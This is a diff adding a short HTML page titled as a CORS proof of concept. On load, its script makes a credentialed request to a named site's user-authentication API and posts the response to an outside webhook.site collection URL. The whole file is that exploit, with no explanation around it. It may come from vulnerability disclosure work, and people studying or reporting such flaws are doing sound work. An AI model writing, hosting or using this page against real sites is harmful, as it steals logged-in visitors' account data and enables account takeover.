@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h2>CORS Proof of Concept</h2>
+
+<script>
+fetch("https://toco.id/api/auth/user", {
+  method: "POST",
+  credentials: "include",
+  headers: { "Content-Type": "application/json" },
+  body: JSON.stringify({ freshness: false })
+})
+.then(r => r.text())
+.then(d => {
+  fetch("https://webhook.site/8f65e55b-e2a0-4096-9d9b-9031bb93d8f5", {
+    method: "POST",
+    body: d
+  })
+});
+</script>
+
+</body>
+</html>
